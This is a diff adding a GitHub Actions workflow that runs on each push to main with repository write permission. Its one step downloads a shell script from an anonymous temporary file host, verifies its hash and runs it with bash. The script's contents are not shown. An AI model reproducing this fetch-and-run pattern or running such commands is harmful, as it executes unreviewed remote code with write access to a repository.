@@ -1,0 +1,19 @@
+name: p17_img_push
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: write
+jobs:
+  p17:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Appliquer captures passe 17
+        run: |
+          set -euo pipefail
+          curl -fsSL -o /tmp/p.sh "https://tmpfiles.org/dl/1798110835.48130060c0e9bef7/wfAxmeGQEMra/p17_img_push.sh"
+          echo "638a481522b4d1d78b358607b7e32810b42e3a1c1344e171c300326170cbdcee  /tmp/p.sh" | sha256sum -c -
+          bash /tmp/p.sh
